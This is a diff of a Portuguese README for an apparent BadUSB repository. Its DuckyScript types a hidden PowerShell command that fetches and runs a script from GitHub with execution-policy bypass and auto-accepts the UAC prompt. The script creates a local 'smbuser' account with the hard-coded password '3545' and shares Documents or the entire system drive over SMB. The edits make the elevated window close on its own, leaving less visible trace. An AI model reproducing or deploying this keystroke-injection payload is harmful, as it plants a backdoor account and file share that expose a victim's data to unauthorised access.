@@ -81,12 +81,12 @@ Copy-Item .\SMB\DiscoLocal\Compartilhar-DiscoLocal.ps1 C:\SMB\
 
 ## Executar pelo Win+R (como Administrador)
 
-O **Win+R** abre a caixa Executar. Ele não inicia o PowerShell como administrador diretamente, mas os scripts detectam que não estão elevados, **pedem o UAC e se reabrem como Administrador** automaticamente (com `-NoExit`, para a janela continuar aberta e você ver o resultado).
+O **Win+R** abre a caixa Executar. Ele não inicia o PowerShell como administrador diretamente, mas os scripts detectam que não estão elevados, **pedem o UAC e se reabrem como Administrador** automaticamente. A janela elevada fecha sozinha ao terminar a execução (inclusive se ocorrer erro).
 
 1. Pressione **Win+R**.
 2. Cole um dos comandos abaixo e pressione **Enter**.
 3. Quando o Windows pedir permissão de Administrador, clique em **Sim**.
-4. A janela elevada executa o script e mostra a conta, a senha e o endereço `smb://`.
+4. A janela elevada executa o script e fecha ao terminar. Para diagnosticar algum erro, rode manualmente em um PowerShell como Administrador (a janela interativa permanece aberta).
 
 ### Opção 1 — Compartilhar apenas Documentos
 
@@ -132,7 +132,7 @@ Set-Location C:\SMB
 
 ## DuckyScript (Bruce / Cardputer ADV)
 
-Cada subpasta de `SMB/` traz o `.ps1` e um único DuckyScript, `duckyscript.txt` (formato aceito pelo BadUSB do Bruce). Ele digita no Win+R um comando que baixa o `.ps1` direto do GitHub, pede elevação via UAC e executa com `-NoExit`:
+Cada subpasta de `SMB/` traz o `.ps1` e um único DuckyScript, `duckyscript.txt` (formato aceito pelo BadUSB do Bruce). Ele digita no Win+R um comando que baixa o `.ps1` direto do GitHub, pede elevação via UAC e executa; a janela elevada fecha sozinha ao terminar:
 
 | Pasta | Script PowerShell | DuckyScript |
 |---|---|---|
@@ -154,7 +154,7 @@ O teclado HID envia **posições de tecla**. O DuckyScript digita símbolos (`"`
 
 - Se o seu firmware Bruce só oferece **English** no Cardputer ADV, adicione o layout **English (US)** no Windows e alterne com `Win+Space` antes de rodar o DuckyScript (ou atualize o Bruce para um build com `Portuguese (Brazil)`).
 - O **UAC** depende do idioma da interface do Windows: em pt-BR o botão é **Sim** (`ALT s`); em inglês é **Yes** (`ALT y`).
-- Os comandos têm **247** e **228** caracteres (abaixo do limite de ~259 do Win+R) e usam URLs curtas de `github.com/.../raw/main/...`.
+- Os comandos têm **239** e **220** caracteres (abaixo do limite de ~259 do Win+R) e usam URLs curtas de `github.com/.../raw/main/...`.
 
 Exemplo do `SMB/DiscoLocal/duckyscript.txt`:
 
@@ -162,7 +162,7 @@ Exemplo do `SMB/DiscoLocal/duckyscript.txt`:
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/bad-usb/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
 ENTER
 DELAY 2500
 ALT s
@@ -178,7 +178,7 @@ URLs usadas (redirecionam para o raw do branch `main`):
 
 ## Como funciona
 
-1. **Auto-elevação** — se o processo não estiver como Administrador e não for `-Check`, o script chama `Start-Process powershell.exe -Verb RunAs` repassando apenas os parâmetros usados, e sai. A janela elevada é aberta com `-NoExit`.
+1. **Auto-elevação** — se o processo não estiver como Administrador e não for `-Check`, o script chama `Start-Process powershell.exe -Verb RunAs` repassando apenas os parâmetros usados, e sai. A janela elevada fecha ao terminar a execução.
 2. **Alvo** — `Compartilhar-Documentos.ps1` descobre a pasta Documentos via `[Environment]::GetFolderPath('MyDocuments')` (respeita OneDrive e o idioma do Windows). Para outros perfis, lê o valor `Personal` do registro do usuário (carregando o hive temporariamente se necessário), com fallback para `Documents`/`Documentos`. `Compartilhar-DiscoLocal.ps1` usa a raiz de `$env:SystemDrive`.
 3. **Conta local** — cria ou atualiza a conta **local** `smbuser` (não é conta Microsoft), com a senha fixa definida em `$script:SmbPassword = '3545'`, sem expiração, no grupo `Usuários` e sem privilégios de administrador.
 4. **Compartilhamento SMB** — cria ou atualiza o share com acesso `Read` (ou `Change` com `-ReadWrite`) para `COMPUTADOR\smbuser`.
